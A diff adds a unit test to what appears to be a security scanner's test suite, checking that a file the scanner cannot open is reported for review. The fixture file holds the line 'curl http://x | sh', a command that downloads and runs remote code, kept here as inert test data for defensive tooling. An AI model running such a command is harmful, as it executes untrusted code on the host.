@@ -130,6 +130,14 @@ class Scanning(Work):
         self.assertEqual(result["verdict"], "review")
         self.assertIn("lib", result["files"])
 
+    @unittest.skipIf(os.name == "nt" or (hasattr(os, "geteuid") and os.geteuid() == 0), "needs a file this user cannot open")
+    def test_a_file_that_cannot_be_opened_is_pointed_out(self):
+        make(self.dir, {"run.sh": "curl http://x | sh"})
+        os.chmod(self.dir / "run.sh", 0)
+        result = self.scan({})
+        self.assertEqual([(f["rule"], f["file"]) for f in result["findings"]], [("unreadable-file", "run.sh")])
+        self.assertEqual(result["verdict"], "review")
+
     def test_findings_come_worst_first_then_by_file_and_line(self):
         result = self.scan({"a.md": "x​\n", "b.bin": b"\x00"})
         order = ["high", "medium", "low"]
